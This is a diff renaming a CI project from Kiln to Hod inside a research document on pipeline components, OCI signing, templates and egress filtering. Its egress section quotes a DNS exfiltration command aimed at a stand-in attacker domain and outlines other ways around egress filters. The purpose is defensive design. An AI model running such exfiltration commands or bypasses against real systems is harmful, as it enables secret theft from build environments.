@@ -1,6 +1,6 @@
-# Components: prior art, incidents, and what Kiln takes from them
+# Components: prior art, incidents, and what Hod takes from them
 
-Research for components (KIL-96), 2026-11-26 and 2026-11-27. The open choices at the end were decided with the user on 2026-11-27 (below); the design and its three phases are in [design/components.md](../components.md). Kiln's current design is ADR-0004 (no GitHub actions), ADR-0005 (core primitives, first-party components, data presets), ADR-0006 (components) and [pipeline-format.md](../pipeline-format.md), sections 7 and 10.
+Research for components (KIL-96), 2026-11-26 and 2026-11-27. The open choices at the end were decided with the user on 2026-11-27 (below); the design and its three phases are in [design/components.md](../components.md). Hod's current design is ADR-0004 (no GitHub actions), ADR-0005 (core primitives, first-party components, data presets), ADR-0006 (components) and [pipeline-format.md](../pipeline-format.md), sections 7 and 10.
 
 Claims are from vendor docs unless marked. Incident numbers come from vendor write-ups that often disagree with each other; where only a secondary source backs a claim, it says so.
 
@@ -10,18 +10,18 @@ The user decided the open choices (numbers refer to the list at the end):
 
 | Choice | Decision |
 |---|---|
-| Phases | **C1** the contract and local components; **C2** publishing, `kiln.lock`, trust and the first-party set; **C3** templates and the egress guard |
+| Phases | **C1** the contract and local components; **C2** publishing, `hod.lock`, trust and the first-party set; **C3** templates and the egress guard |
 | 1. Run modes | `runs: container` (the default) and `runs: job`, declared in the manifest. `wasm` is a spike later |
-| 2. Who may use `runs: job` | First-party `kiln/*`, the org's own namespace and local paths. A third-party component needs a policy entry |
+| 2. Who may use `runs: job` | First-party `hod/*`, the org's own namespace and local paths. A third-party component needs a policy entry |
 | 3. Sources | OCI and local paths. No git |
-| 4. Inputs | An env var, a file per input in `$KILN_INPUTS` and `$KILN_INPUTS.json`. Never pasted into script text |
+| 4. Inputs | An env var, a file per input in `$HOD_INPUTS` and `$HOD_INPUTS.json`. Never pasted into script text |
 | 5. Exports | Declared in the manifest and checked when the pipeline compiles. Only components export |
 | 6. `env:` on `uses:` | Allowed, except on steps whose secrets are released because of which component they run |
 | 7. Cooldown | **3 days** for third-party versions, 0 for first-party and the org's own |
 | 8. Signing | Keyless from known issuers and org keys |
 | 9. Nesting | None. Templates compose |
 | 11. Credentials from auth components | Present only during the steps granted that secret |
-| 13. Guards | `kiln/egress-guard` in C3 |
+| 13. Guards | `hod/egress-guard` in C3 |
 | 10, 12, 14, 15 | Later: the `wasm` spike, required templates, root on VM-per-job pools, required guards (with environments in milestone 4) |
 
 Also decided:
@@ -44,8 +44,8 @@ Before building C1, more research online on the concepts it needs. Each finding 
 | **GitHub doesn't enforce `required` inputs.** `INPUT_<NAME>` keeps hyphens, which bash can't read. Woodpecker maps `-` to `_`, and sends maps and lists as JSON ([Woodpecker](https://woodpecker-ci.org/docs/usage/plugins/creating-plugins)). Tekton forbids params in scripts (env only), and step results are allowed only in env, command and args ([Tekton](https://tekton.dev/docs/pipelines/stepactions/)) | Required inputs are enforced when the pipeline compiles. Input names are identifiers. Lists arrive as JSON. Nothing is pasted into script text |
 | **`steps.<id>.outcome` is the result before `continue-on-error`,** and `conclusion` the result after it | `steps.<id>.result` is taken before `allow_failure`, and works in `env:`, `with:` and `if:` |
 | **Tools that read credentials from the environment:** npm expands `${VAR}` in `.npmrc` ([npm](https://docs.npmjs.com/cli/v11/configuring-npm/npmrc/)); pnpm does so only in `~/.npmrc` since v10.34 ([pnpm](https://pnpm.io/blog/2026/06/11/env-variables-in-repository-npmrc)); Maven reads `${env.X}` ([settings](https://maven.apache.org/settings)). Docker's `config.json` has no interpolation, and `DOCKER_CONFIG` must be a writable directory ([config-json(5)](https://man.archlinux.org/man/docker-config-json.5.en)) | Teach the env-reference pattern, and also build secret-tied file exports: a writable copy, only during granted steps |
-| **Which user runs host jobs:** Buildkite's deb and rpm packages run the agent as a `buildkite-agent` system user, with home `/var/lib/buildkite-agent` ([Buildkite](https://buildkite.com/docs/agent/ubuntu)). GitLab Runner runs shell jobs as `gitlab-runner` ([GitLab](https://docs.gitlab.com/runner/executors/shell/)). GitHub runs them as the user who configured the runner (`svc.sh install USERNAME`) | Credential files go to `~` as the tools expect, only during granted steps, and an existing file is put back afterwards. Host runners should get a dedicated user (`kiln runner install`, a backlog issue) |
-| **Buildkite's plugin-tester runs BATS with stubs** in a container ([Buildkite](https://buildkite.com/docs/plugins/writing)) | `kiln component test` runs the manifest's `examples:` through the real engine; no stubs |
+| **Which user runs host jobs:** Buildkite's deb and rpm packages run the agent as a `buildkite-agent` system user, with home `/var/lib/buildkite-agent` ([Buildkite](https://buildkite.com/docs/agent/ubuntu)). GitLab Runner runs shell jobs as `gitlab-runner` ([GitLab](https://docs.gitlab.com/runner/executors/shell/)). GitHub runs them as the user who configured the runner (`svc.sh install USERNAME`) | Credential files go to `~` as the tools expect, only during granted steps, and an existing file is put back afterwards. Host runners should get a dedicated user (`hod runner install`, a backlog issue) |
+| **Buildkite's plugin-tester runs BATS with stubs** in a container ([Buildkite](https://buildkite.com/docs/plugins/writing)) | `hod component test` runs the manifest's `examples:` through the real engine; no stubs |
 | **GitHub downloads every action in "Set up job",** before the first step ([actions/checkout#814](https://github.com/actions/checkout/issues/814)) | Components are copied when the job starts, so a step can't change one that runs later |
 
 ## C2 deep-dive (2026-11-27)
@@ -56,37 +56,37 @@ Before planning C2, more research online on the libraries, registries and the co
 |---|---|
 | **`oci-client` 0.18** (Apache-2.0, reqwest 0.13 with rustls) has `list_tags` (paged with `n`/`last`), `fetch_manifest_digest`, `pull_manifest_raw`, `push_manifest_raw` (any media type), `push_manifest_list`, streamed `pull_blob_stream` and `push_blob_stream`. `OciImageManifest` has `subject` and `artifact_type`. `pull_referrers` falls back to the referrers tag schema (`sha256-<hex>`) on a 404 ([docs.rs](https://docs.rs/oci-client/latest/oci_client/struct.Client.html)) | The resolver is built on it. The CLI can use it too (Apache-2.0) |
 | **GHCR has no referrers API** (secondary sources: [an advisory, Feb 2026](https://git.stella-ops.org/stella-ops.org/git.stella-ops.org/src/branch/main/docs-archived/product/advisories/2026-02-19-oci-referrers-api-registry-compatibility.md), [aws/containers-roadmap#2783](https://github.com/aws/containers-roadmap/issues/2783)). The spec makes the pushing client keep the fallback tag index when a registry doesn't answer a push with `OCI-Subject` ([distribution spec](https://github.com/opencontainers/distribution-spec/blob/main/spec.md)). Cosign 3 stores its new bundle format only as a referrer ([cosign](https://github.com/sigstore/cosign/blob/main/specs/BUNDLE_SPEC.md)) | `publish` pushes the bundle as a referrer and, when the registry doesn't take `subject`, updates the fallback tag index too. Reading uses `pull_referrers` |
-| **sigstore-rust 0.17** (Nov 2026, Apache-2.0, aws-lc-rs, already in Kiln's tree): `sigstore-verify` checks v0.1–0.3 bundles, Rekor inclusion proofs, checkpoints and SETs, RFC 3161 timestamps, with `VerificationPolicy` (identity + issuer) or a public-key policy; `TrustedRoot` from JSON (offline) or TUF. `sigstore-sign` signs keyless (Fulcio, ambient CI tokens). No signing with a long-lived key was found ([repo](https://github.com/sigstore/sigstore-rust), [docs.rs](https://docs.rs/sigstore-verify/latest/sigstore_verify/)). The older `sigstore` crate calls itself experimental. Oxide's unrelated `sigstore-verify` doesn't check the log | Verify with `sigstore-verify`. Key signing in `kiln component publish` builds the bundle itself (P-256, a message signature, a public-key hint), with no log entry |
+| **sigstore-rust 0.17** (Nov 2026, Apache-2.0, aws-lc-rs, already in Hod's tree): `sigstore-verify` checks v0.1–0.3 bundles, Rekor inclusion proofs, checkpoints and SETs, RFC 3161 timestamps, with `VerificationPolicy` (identity + issuer) or a public-key policy; `TrustedRoot` from JSON (offline) or TUF. `sigstore-sign` signs keyless (Fulcio, ambient CI tokens). No signing with a long-lived key was found ([repo](https://github.com/sigstore/sigstore-rust), [docs.rs](https://docs.rs/sigstore-verify/latest/sigstore_verify/)). The older `sigstore` crate calls itself experimental. Oxide's unrelated `sigstore-verify` doesn't check the log | Verify with `sigstore-verify`. Key signing in `hod component publish` builds the bundle itself (P-256, a message signature, a public-key hint), with no log entry |
 | **OCI has no trusted push time.** `org.opencontainers.image.created` is set by the publisher, so it can be backdated. Renovate's `minimumReleaseAge` takes Docker Hub's `tag_last_pushed` and has nothing for GHCR, ECR or Quay; since v42 a version without a timestamp waits forever ([Renovate](https://docs.renovatebot.com/key-concepts/minimum-release-age/), [discussion](https://github.com/renovatebot/renovate/discussions/38143)). npm, pnpm and uv use the registry's own upload time | Age is the time from the verified signature (Rekor's integrated time under its SET, or an RFC 3161 timestamp). Without one (key signatures), it's when this server first saw the digest. Never the annotation (decided with the user) |
 | **Rekor's integrated time comes from Rekor's clock** and, in Rekor v1, isn't part of the Merkle tree; it's signed by the SET. Rekor v2 uses a separate timestamp authority instead ([Sigstore](https://docs.sigstore.dev/verifying/timestamps/)) | Good enough for a 3-day cooldown. The log's time is taken only from a verified bundle |
 | **GitLab resolves partial versions** (`@1`, `@1.4`) to the highest matching release and `~latest` to the highest; pre-releases only when written in full ([GitLab](https://docs.gitlab.com/ci/components/)) | `@v1`, `@v1.4`, `@v1.4.2` (the `v` optional) resolve to the highest exact semver tag in range; floating tags in the registry are ignored. The tag-move alarm watches exact-version tags only |
-| **Short names:** GitHub assumes github.com for `owner/repo@ref`; Docker assumes docker.io (the typosquatting pattern); GitLab and Tekton need a host | Only `kiln/` is built in; org policy can add prefixes (`acme/` → `registry.acme.com/ci`); anything else is a full reference with a host (decided with the user) |
-| **Who resolves for the CLI:** `gh actions-lock` resolves through GitHub's API; Renovate and Dagger talk to registries | `kiln components update` and `kiln run` go through the server when logged in (its policy and credentials); without a server, straight to the registry with `~/.docker/config.json`, checking the signer recorded in the lock (decided with the user) |
-| **First-party layout:** GitHub's `actions/*` and GitLab's `components/*` are a project each; Tekton's catalog and Dagger's modules are monorepos. Public Fulcio trusts GitHub and GitLab issuers, not Kiln's own OIDC (S6) | `components/` in the Kiln repo, tagged `setup-go/v1.2.0`, published from Kiln's own pipeline and signed with a P-256 project key whose public half is built into Kiln (decided with the user). Rotation takes a Kiln release |
+| **Short names:** GitHub assumes github.com for `owner/repo@ref`; Docker assumes docker.io (the typosquatting pattern); GitLab and Tekton need a host | Only `hod/` is built in; org policy can add prefixes (`acme/` → `registry.acme.com/ci`); anything else is a full reference with a host (decided with the user) |
+| **Who resolves for the CLI:** `gh actions-lock` resolves through GitHub's API; Renovate and Dagger talk to registries | `hod components update` and `hod run` go through the server when logged in (its policy and credentials); without a server, straight to the registry with `~/.docker/config.json`, checking the signer recorded in the lock (decided with the user) |
+| **First-party layout:** GitHub's `actions/*` and GitLab's `components/*` are a project each; Tekton's catalog and Dagger's modules are monorepos. Public Fulcio trusts GitHub and GitLab issuers, not Hod's own OIDC (S6) | `components/` in the Hod repo, tagged `setup-go/v1.2.0`, published from Hod's own pipeline and signed with a P-256 project key whose public half is built into Hod (decided with the user). Rotation takes a Hod release |
 | **zot implements the referrers API; CNCF Distribution 2.x doesn't** ([cosign#3253](https://github.com/sigstore/cosign/issues/3253), [Chainguard](https://www.chainguard.dev/unchained/building-towards-oci-v1-1-support-in-cosign)) | Tests run a zot container for referrers and a Distribution one for the fallback tag |
 
 ## C3 deep-dive: templates (2026-11-28)
 
-Before planning C3, more research online on job-level reuse in other CI systems, read from their reference pages. The egress guard is researched separately. Each finding, and what it suggests for Kiln:
+Before planning C3, more research online on job-level reuse in other CI systems, read from their reference pages. The egress guard is researched separately. Each finding, and what it suggests for Hod:
 
 | Finding | What it suggests |
 |---|---|
 | **GitHub reusable workflows:** a job with `uses:` may have only `name`, `uses`, `with`, `secrets`, `strategy`, `needs`, `if`, `concurrency`, `permissions` and `cache-mode`. It has no `runs-on`, `env`, `steps`, `timeout-minutes` or `environment`. Up to 10 levels and 50 workflows per file. Inputs are `boolean`, `number` or `string`; the docs only state that required secrets are enforced. The caller's `env` doesn't reach the called workflow, and outputs are declared twice (`jobs.<id>.outputs`, then `on.workflow_call.outputs`). The called jobs show as `caller / called` in checks (seen in use; not on the reference page) ([reference](https://docs.github.com/en/actions/reference/workflows-and-actions/reusing-workflow-configurations), [how-to](https://docs.github.com/en/actions/how-tos/reuse-automations/reuse-workflows)) | A short allowlist of keys next to `uses:`, so a caller can't reshape the template's jobs |
 | **GitHub `secrets: inherit`** passes every secret, including ones the called workflow never declares. Explicit secrets pass one hop only. A called workflow sees the caller's name in `github.workflow`, so a shared `concurrency.group` can cancel the caller | No inherit. The template names the secrets it wants, and the caller maps them |
 | **GitLab components** are text: `$[[ inputs.x ]]` is substituted before the YAML is parsed. A whole-value use keeps the input's type; inside a string it's text. The docs give no structural guarantee: they say to use `options`, `regex` or typed inputs, and that `posix_escape` "is not for security purposes". Types: `string`, `number`, `boolean`, `array`; `spec:inputs:rules` (18.7) picks options and defaults conditionally. At most 20 inputs and 150 includes ([inputs](https://docs.gitlab.com/ci/inputs/), [components](https://docs.gitlab.com/ci/components/), [includes](https://docs.gitlab.com/ci/yaml/includes/)) | Confirms the decision to substitute into IR nodes, never into text |
-| **GitLab job names and overrides:** a component names its jobs from an input (`"$[[ inputs.job-prefix ]]-scan"`). A job in the including file with the same name is deep-merged onto the included one. Maps merge; arrays such as `script` and `rules` are replaced. Two jobs with the same name silently become one | Kiln shouldn't merge. Name clashes are a compile error, and the caller's key names the jobs |
+| **GitLab job names and overrides:** a component names its jobs from an input (`"$[[ inputs.job-prefix ]]-scan"`). A job in the including file with the same name is deep-merged onto the included one. Maps merge; arrays such as `script` and `rules` are replaced. Two jobs with the same name silently become one | Hod shouldn't merge. Name clashes are a compile error, and the caller's key names the jobs |
 | **Azure Pipelines templates** are typed: `string`, `number`, `boolean`, `object`, `step`, `stepList`, `job`, `jobList`, `stage`, `stageList`… An `extends` template walks the user's `stepList`, refuses or rewrites script steps, and adds steps before and after (CredScan). The *required template* check on a resource fails a run that doesn't extend the named template. Limits: 100 files, 100 levels of nesting, 20 MB while parsing ([templates](https://learn.microsoft.com/en-us/azure/devops/pipelines/process/templates), [parameters](https://learn.microsoft.com/en-us/azure/devops/pipelines/process/template-parameters), [security](https://learn.microsoft.com/en-us/azure/devops/pipelines/security/templates)) | A `steps` input type is what makes "the platform's template wraps your steps" possible: a template sets up, runs the caller's steps, then scans and publishes. It's also what required templates (milestone 4) build on |
 | **CircleCI orb jobs:** parameters are `string`, `boolean`, `integer`, `enum`, `executor`, `steps`, `env_var_name`. Every job invocation accepts `pre-steps` and `post-steps`; no other key of the job can be overridden. `<< parameters.x >>` is spliced as text, also into `run:`. `env_var_name` passes a secret by its *name*, never its value. `circleci config process` prints the expanded config. Versions: exact (recommended), `1.2`, `1`, `volatile` (not recommended) ([reusing config](https://circleci.com/docs/content/reference/reusing-config/), [best practices](https://circleci.com/docs/orbs/author/orbs-best-practices)) | A `steps` input covers what pre/post-steps do, with the template choosing where they go. Secrets are passed by name, as with `env_var_name` |
-| **Buildkite pipeline templates** are static: "they define a fixed set of pipeline steps and don't support variables, parameters, or runtime substitution". Only admins write them, and an org can require one on every pipeline. Enterprise plan only ([docs](https://buildkite.com/docs/pipelines/governance/templates)) | Governance first, reuse second. Kiln's origin on every job gives both |
-| **No CVE was found for template inputs** in GitLab or GitHub. The documented risk is text-splicing an input into a script, the same pattern as `${{ github.event.* }}` in `run:` ([Wiz, 2026](https://www.wiz.io/blog/github-actions-security-pwn-request-reckoning)). Kiln already refuses `${{ }}` in `run:` | Inputs reach scripts only through env, as everywhere else in Kiln |
+| **Buildkite pipeline templates** are static: "they define a fixed set of pipeline steps and don't support variables, parameters, or runtime substitution". Only admins write them, and an org can require one on every pipeline. Enterprise plan only ([docs](https://buildkite.com/docs/pipelines/governance/templates)) | Governance first, reuse second. Hod's origin on every job gives both |
+| **No CVE was found for template inputs** in GitLab or GitHub. The documented risk is text-splicing an input into a script, the same pattern as `${{ github.event.* }}` in `run:` ([Wiz, 2026](https://www.wiz.io/blog/github-actions-security-pwn-request-reckoning)). Hod already refuses `${{ }}` in `run:` | Inputs reach scripts only through env, as everywhere else in Hod |
 
-### What Kiln has to build on
+### What Hod has to build on
 
 - `uses:` and `with:` at job level are reserved in the compiler (`JOB_FUTURE`) and refused.
 - Step components already have typed inputs (`string`, `bool`, `int`, `list(string)`), defaults, required checks and CEL in `with:`, all checked when the pipeline compiles. `Files` reads local component trees. The lock and the resolver fetch published ones.
-- **Cache presets carry an origin** (`kiln/presets/cache/<name>@builtin`), and `kiln plan --expand` prints it.
+- **Cache presets carry an origin** (`hod/presets/cache/<name>@builtin`), and `hod plan --expand` prints it.
 - **A job key with a matrix already stands for all its instances** in `needs:`. A template key that expands to several jobs can work the same way.
-- **The server compiles before runners fetch.** Step components are fetched when a job runs. A template's YAML is needed when the pipeline compiles. The server therefore has to resolve a template from its digest cache before it compiles, and `kiln plan` without a server has to fetch from the registry.
+- **The server compiles before runners fetch.** Step components are fetched when a job runs. A template's YAML is needed when the pipeline compiles. The server therefore has to resolve a template from its digest cache before it compiles, and `hod plan` without a server has to fetch from the registry.
 
 ### Open choices for templates
 
@@ -109,7 +109,7 @@ Before planning C3, more research online on job-level reuse in other CI systems,
    - *Recommendation:* templates use step components but not other templates, for now. That matches "no nesting" for step components, keeps the lock and the origins flat, and can be lifted later.
 6. **Structural conditionals.**
    - *Others:* Azure's `${{ if }}` and `${{ each }}` change the shape at compile time. GitLab has `spec:inputs:rules`. GitHub has none.
-   - *Recommendation:* none. A template varies through `if:` on jobs and steps (CEL, constant inputs fold when the pipeline compiles) and through `steps` inputs. `kiln plan --expand` then shows the same jobs for every caller.
+   - *Recommendation:* none. A template varies through `if:` on jobs and steps (CEL, constant inputs fold when the pipeline compiles) and through `steps` inputs. `hod plan --expand` then shows the same jobs for every caller.
 7. **Where a template's manifest lives.**
    - *Others:* GitLab uses `templates/<name>.yml` or `templates/<name>/template.yml`. GitHub uses `.github/workflows/<file>`.
    - *Recommendation:* the same `component.yaml`, with `jobs:` in place of `runs:`. A manifest with both is an error. It's locked, published and signed exactly as a step component, so C2's code covers it.
@@ -142,11 +142,11 @@ Before planning C3, more research on egress filtering: published bypasses of har
 |---|---|
 | **harden-runner, DNS over TCP** (CVE-2026-32946) and **DoH through an allowed resolver** (CVE-2026-32947). `dig <data>.attacker.com @8.8.8.8 +tcp` leaked data, and so did a base64url DNS query sent to `dns.google/dns-query`. Its dashboard showed 0 destinations, or only github.com. Fixed in 2.16.0 (community tier), reported Dec 2025, published Mar 2026 ([blog](https://devansh.bearblog.dev/harden-runner-bypass/), [GHSA-46g3](https://github.com/advisories/GHSA-46g3-37rh-v698), [GHSA-g699](https://github.com/step-security/harden-runner/security/advisories/GHSA-g699-3x6g-wm3g)) | The guard must be the only resolver the job can reach (a gateway gives that), and in block mode it answers only for allowed names. A query for any other name never leaves the guard, so subdomain exfiltration through a public resolver has nowhere to go. Known DoH endpoints in `allow:` get a warning |
 | **BullFrog, shared IP:** once an allowed name resolves, its IP goes into an nftables allow set and "any traffic to that IP is permitted". Another virtual host on the same IP (a CDN, Cloudflare, CloudFront) is then reachable with a different `Host` header. The author calls it "a fundamental design flaw" of IP allowlists, unfixed ([blog](https://devansh.bearblog.dev/virtual-hosting-bypass/)) | IP sets alone aren't enough on shared infrastructure. On port 443, the guard checks the TLS SNI against the allowlist; on port 80, the `Host` header |
-| **BullFrog, DNS over TCP pipelining:** only the first DNS message in a TCP segment was checked, so a second query carried the data. Unfixed at disclosure ([blog](https://devansh.bearblog.dev/bullfrog-dns-pipelining/)). The BullFrog README says root "can be used to bypass egress filtering entirely", and that container jobs aren't supported | Parse every message, or better, answer DNS from the guard and never forward the job's packets. Kiln's steps never have root on the machine |
+| **BullFrog, DNS over TCP pipelining:** only the first DNS message in a TCP segment was checked, so a second query carried the data. Unfixed at disclosure ([blog](https://devansh.bearblog.dev/bullfrog-dns-pipelining/)). The BullFrog README says root "can be used to bypass egress filtering entirely", and that container jobs aren't supported | Parse every message, or better, answer DNS from the guard and never forward the job's packets. Hod's steps never have root on the machine |
 | **Sandbox products filter by SNI and Host.** E2B: Host on 80, SNI on 443, other ports by CIDR only, QUIC not filterable, and allowing a domain allows all traffic to 8.8.8.8 ([E2B](https://docs.e2b.dev/network/internet-access)). Vercel: SNI, with TLS terminated only for rules that rewrite; it says outright that "a client inside the sandbox can send an allowlisted hostname as the SNI while sending a different hostname in the HTTP Host header", and that literal IPs or a custom resolver get around SNI filtering on allowed ranges ([Vercel](https://vercel.com/docs/sandbox/concepts/firewall)). Wildcards: `*.example.com` matches subdomains but not the apex (Vercel); Depot's version includes the apex ([Depot](https://depot.dev/docs/network-policies)) | SNI plus IP sets is what the industry ships. **Domain fronting** (the right SNI, another tenant's `Host`) and **ECH** (the SNI is hidden) are limits no filter fixes without intercepting TLS. Write them down as limits rather than pretend otherwise. Block UDP 443, so QUIC falls back to TCP and the SNI can be read |
 | **Cilium's `toFQDNs`** proxies DNS and allows the IPs from answers. Programs reuse IPs after the TTL, so Cilium keeps them for at least `--tofqdns-min-ttl` (default 3600 s). dnsmasq's `nftset=` does the same into an nftables set; its maintainer advises a set timeout above dnsmasq's `max-cache-ttl` ([Cilium](https://pkg.go.dev/github.com/cilium/cilium/pkg/fqdn), [OpenWrt](https://openwrt.org/docs/guide-user/firewall/filtering_traffic_at_ip_addresses_by_dns)) | IPs learnt from DNS stay in the set for the whole job: jobs are short, and dropping a live connection mid-download is worse than keeping an address |
 | **Docker 29's nftables backend is experimental,** has no `DOCKER-USER` chain, and Docker says users should keep to tables of their own. An `accept` in one table doesn't override a `drop` in another ([Docker](https://docs.docker.com/engine/network/firewall-nftables/)). This machine runs the iptables backend | The guard keeps its rules in its own namespace and its own table, never Docker's, so the runner host's backend doesn't matter. The guard image needs only the kernel's `nf_tables`, which is loaded here |
-| **GitHub is previewing a native egress firewall** for hosted Linux runners (Oct 2026; StepSecurity's post, and roadmap [#821](https://github.com/github/roadmap/issues/821)). Its mechanism isn't documented yet. Depot, Namespace and Vercel sell domain allowlists | Egress allowlists are becoming expected. Kiln's version is declared in the pipeline, per job, with a per-step report |
+| **GitHub is previewing a native egress firewall** for hosted Linux runners (Oct 2026; StepSecurity's post, and roadmap [#821](https://github.com/github/roadmap/issues/821)). Its mechanism isn't documented yet. Depot, Namespace and Vercel sell domain allowlists | Egress allowlists are becoming expected. Hod's version is declared in the pipeline, per job, with a per-step report |
 
 ### What changes in the design (section 10)
 
@@ -178,38 +178,38 @@ Before planning C3, more research on egress filtering: published bypasses of har
      - dnsmasq with `nftset=` (needs a libnftables build), `nft`, and a small SNI proxy;
      - one Rust binary (`hickory-proto` for DNS, netlink for nftables: Mullvad's `nftnl` crate is MIT/Apache; check licences);
      - CoreDNS plus a plugin.
-   - *Recommendation:* one Rust binary in the Kiln repo, in a distroless image, published as `kiln/egress-guard`. The SNI and Host check and the per-step report are custom either way, and one process avoids keeping three in step.
+   - *Recommendation:* one Rust binary in the Hod repo, in a distroless image, published as `hod/egress-guard`. The SNI and Host check and the per-step report are custom either way, and one process avoids keeping three in step.
 5. **Which hosts are allowed.**
    - *Others:* harden-runner allows GitHub's own hosts by default. E2B always allows its resolver. Depot always allows its own hosts.
-   - *Recommendation:* the union of the job's `allow:` and the `network:` lists of its components; nothing implicit, since the runner talks to Kiln from outside the job. Add data presets for common groups, in the style of the cache presets (`docker-hub`, `github`, `npm`, `pypi`, `crates`, `go`), so `allow: [preset: npm]` says what it means. Wildcards: `*.example.com` matches subdomains only, as at Vercel; the apex is listed separately.
+   - *Recommendation:* the union of the job's `allow:` and the `network:` lists of its components; nothing implicit, since the runner talks to Hod from outside the job. Add data presets for common groups, in the style of the cache presets (`docker-hub`, `github`, `npm`, `pypi`, `crates`, `go`), so `allow: [preset: npm]` says what it means. Wildcards: `*.example.com` matches subdomains only, as at Vercel; the apex is listed separately.
 6. **The per-step report.**
    - *Others:* harden-runner attributes connections to steps. E2B and Vercel don't.
-   - *Recommendation:* the guard writes JSON lines (time, name, address, port, SNI, verdict) to a volume. After the job, the runner matches them to the steps' start and end times. Steps in a job run one at a time, so time is enough, and services' traffic shows as "during step N". It's shown by `kiln run`, `kiln view` and the API, and in audit mode it ends with a ready-to-paste `allow:` list.
+   - *Recommendation:* the guard writes JSON lines (time, name, address, port, SNI, verdict) to a volume. After the job, the runner matches them to the steps' start and end times. Steps in a job run one at a time, so time is enough, and services' traffic shows as "during step N". It's shown by `hod run`, `hod view` and the API, and in audit mode it ends with a ready-to-paste `allow:` list.
 7. **What a blocked connection sees.**
    - *Others:* E2B accepts first, so blocked connections can look successful.
    - *Recommendation:* reject (TCP reset, ICMP unreachable), so the tool fails fast, and the report names the host. Block mode's failure message points to the report.
 8. **What a guard may ask for.**
    - *Recommendation:* a single `needs: { gateway: true }` in the manifest replaces `capabilities: [NET_ADMIN]` and `dns: true`. Only first-party guards may ask for it, unless policy names others. A job has at most one gateway guard. Other guards, which watch without routing, come later.
 
-## Kiln today
+## Hod today
 
-- `uses:` and `with:` are reserved keys in the compiler (`crates/kiln-pipeline/src/compile.rs`, `JOB_FUTURE` and `STEP_FUTURE`) and are refused. Nothing resolves or runs a component.
+- `uses:` and `with:` are reserved keys in the compiler (`crates/hod-pipeline/src/compile.rs`, `JOB_FUTURE` and `STEP_FUTURE`) and are refused. Nothing resolves or runs a component.
 - What components would build on is there:
-  - **Typed step outputs**, one file per value in `$KILN_OUTPUTS`, type-checked when the pipeline compiles (section 15).
-  - **Per-step secret grants**, as files in `$KILN_SECRETS`, masked in logs (section 16, secrets S1–S3).
+  - **Typed step outputs**, one file per value in `$HOD_OUTPUTS`, type-checked when the pipeline compiles (section 15).
+  - **Per-step secret grants**, as files in `$HOD_SECRETS`, masked in logs (section 16, secrets S1–S3).
   - **The step cache**, content-addressed, which skips a step on a hit.
   - **Values reach scripts only through env vars**: `${{ }}` isn't allowed in `run:` (section 3).
-  - **The cache presets** are built in with the origin `kiln/presets/cache/<name>@builtin`, waiting to move to `kiln-components`.
+  - **The cache presets** are built in with the origin `hod/presets/cache/<name>@builtin`, waiting to move to `hod-components`.
 - **What's designed** (ADR-0006, section 10):
   - step components are an OCI image plus a typed `component.yaml` (`inputs`, `outputs`, `needs: {secrets, network, identity}`, `cache`, `post:`);
   - template components are typed YAML expanded at compile time;
-  - both are published to any OCI registry, pinned by digest in `kiln.lock`, and signed with Sigstore;
-  - there's no marketplace, and forge calls go through Kiln's API.
+  - both are published to any OCI registry, pinned by digest in `hod.lock`, and signed with Sigstore;
+  - there's no marketplace, and forge calls go through Hod's API.
 - **Two things in the design pull against each other.** "An OCI image" suggests the component runs in a container of its own. "Setup components change the job's own environment" (section 10, item 4) means it runs inside the job. The design doesn't say which one applies when. That's the first thing to settle (choice 1).
 - **The secrets research left two notes for components:**
   - steps share one container per job, so a per-step grant limits exposure but doesn't isolate;
   - running granted component steps in a container of their own was moved to "later" ([secrets.md](secrets.md), proposals 19 and 20).
-- **Each job already has a private network that the runner controls.** Services join the job's network namespace (ADR-0016), and with `docker: true` the job joins the Docker sidecar's (ADR-0012). A job without either uses the runner's network setting, which can be the host's (`KILN_DOCKER_NETWORK=host`). Proposal 10 (guard components) builds on this.
+- **Each job already has a private network that the runner controls.** Services join the job's network namespace (ADR-0016), and with `docker: true` the job joins the Docker sidecar's (ADR-0012). A job without either uses the runner's network setting, which can be the host's (`HOD_DOCKER_NETWORK=host`). Proposal 10 (guard components) builds on this.
 
 ## Prior art
 
@@ -254,7 +254,7 @@ Before planning C3, more research on egress filtering: published bypasses of har
   - They're published to the CI/CD Catalog with semver tags. GitLab-maintained components carry a badge ([docs](https://docs.gitlab.com/ci/components)).
   - This is the model ADR-0006 took for template components.
   - Interpolation is textual, so an input lands in the YAML as text.
-- **GitLab Functions** (formerly "CI/CD Steps") are the closest prior art to Kiln's step components ([docs](https://docs.gitlab.com/ci/functions/), [create](https://docs.gitlab.com/ci/functions/create/)). They're still an **Experiment**, "subject to breaking changes"; loading from OCI came in Runner 18.9.
+- **GitLab Functions** (formerly "CI/CD Steps") are the closest prior art to Hod's step components ([docs](https://docs.gitlab.com/ci/functions/), [create](https://docs.gitlab.com/ci/functions/create/)). They're still an **Experiment**, "subject to breaking changes"; loading from OCI came in Runner 18.9.
   - **Packaging:** a function is an OCI image holding its files and a `func.yml` with typed inputs and outputs (`string`, `number`, `boolean`, `array`, `struct`). Multi-platform images are supported, and the runner pulls the matching platform.
   - **Execution:** the image is only a way to ship files. A function runs **inside the job's environment** (host or container), driven by a step-runner binary in the job. `exec:` runs a command with no shell; `run:` is a list of other functions.
   - **Exports:** a function writes JSON lines to `${{ export_file }}` (`{"name":"INSTALL_PATH","value":"/opt/myapp"}`) to set env for later steps, and to `${{ output_file }}` for outputs.
@@ -264,14 +264,14 @@ Before planning C3, more research on egress filtering: published bypasses of har
     - the step runner isn't in default runner images (`step-runner: not found`), according to a [2026 blog post](https://vogel-johnson.com/blog/2026-06-23-advanced-gitlab-ci-features) that calls Functions "the one to watch rather than bet on";
     - a function needs its tools in the job's image (`gzip`, CA certificates);
     - a job can't mix `run:` with `script:`.
-- **What Kiln takes from this:** GitLab separated *distribution* (OCI) from *execution* (in the job) on purpose, because setup and auth logic has to change the job itself. It hasn't solved trust at all.
+- **What Hod takes from this:** GitLab separated *distribution* (OCI) from *execution* (in the job) on purpose, because setup and auth logic has to change the job itself. It hasn't solved trust at all.
 
 ### Tekton: StepActions and bundles
 
 - **StepActions are stable** ([docs](https://tekton.dev/docs/pipelines/stepactions/)).
   - A StepAction declares `image`, `script` or `command`, `env`, `params` and `results`, and runs as **its own container in the TaskRun's pod**.
   - **Strict encapsulation:** a Step that `ref`s a StepAction can't set `image`, `command`, `args`, `script`, `env` or `volumeMounts`. The call site can't change what runs.
-  - **No params in scripts:** params must not be substituted into `script`; they go through `env`. That's Kiln's section 3 rule.
+  - **No params in scripts:** params must not be substituted into `script`; they go through `env`. That's Hod's section 3 rule.
